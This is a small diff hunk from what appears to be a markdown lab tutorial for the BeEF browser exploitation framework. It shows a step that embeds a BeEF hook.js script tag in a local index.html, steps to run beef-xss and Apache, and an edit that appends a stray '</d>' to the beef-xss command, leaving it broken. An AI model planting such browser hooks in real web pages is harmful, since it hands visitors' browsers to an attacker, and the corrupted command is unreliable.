@@ -9,7 +9,7 @@ mousepad index.html
 Include <script src="http://127.0.0.1:3000/hook.js"></script>
 
 ## Step 3: Run BeEF and Apache
-sudo beef-xss
+sudo beef-xss </d>
 sudo service apache2 start
 
 ## Step 4: Test hooked browser
